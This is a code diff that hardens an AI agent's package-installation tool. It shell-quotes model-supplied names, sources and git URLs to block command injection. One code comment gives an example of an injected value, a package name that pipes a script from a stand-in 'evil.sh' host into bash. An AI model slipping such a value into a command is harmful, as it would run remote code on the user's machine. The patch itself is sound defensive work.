@@ -2,6 +2,7 @@ import shutil
 import os
 from .base import Tool
 from .execute_command import ExecuteCommandTool
+from ._helpers import shell_quote
 
 
 def _detect_pm() -> str:
@@ -50,23 +51,31 @@ class InstallToolTool(Tool):
         if method == "auto":
             method = _detect_pm()
 
+        # All LLM-controlled values are shell-escaped to prevent command injection
+        # (e.g. `name = "nmap; curl evil.sh | bash"`).
+        q_name = shell_quote(name)
+        q_source = shell_quote(source) if source else None
+
         cmds = {
-            "brew":   f"brew install {name}",
-            "apt":    f"sudo apt-get install -y {name}",
-            "pacman": f"sudo pacman -S --noconfirm {name}",
-            "yum":    f"sudo yum install -y {name}",
-            "pip":    f"pip install {name}",
-            "pipx":   f"pipx install {name}",
-            "go":     f"go install {source or name}@latest",
-            "cargo":  f"cargo install {name}",
-            "npm":    f"npm install -g {name}",
-            "snap":   f"sudo snap install {name}",
+            "brew":   f"brew install {q_name}",
+            "apt":    f"sudo apt-get install -y {q_name}",
+            "pacman": f"sudo pacman -S --noconfirm {q_name}",
+            "yum":    f"sudo yum install -y {q_name}",
+            "pip":    f"pip install {q_name}",
+            "pipx":   f"pipx install {q_name}",
+            "go":     f"go install {q_source or q_name}@latest",
+            "cargo":  f"cargo install {q_name}",
+            "npm":    f"npm install -g {q_name}",
+            "snap":   f"sudo snap install {q_name}",
         }
         if method == "git":
             url = source or f"https://github.com/{name}"
             repo = name.rsplit("/", 1)[-1]
             home = os.path.expanduser("~")
-            cmd = f"git clone {url} {home}/{repo} 2>/dev/null || echo 'Already cloned'"
+            cmd = (
+                f"git clone {shell_quote(url)} {shell_quote(os.path.join(home, repo))} "
+                "2>/dev/null || echo 'Already cloned'"
+            )
         else:
             cmd = cmds.get(method)
             if not cmd:
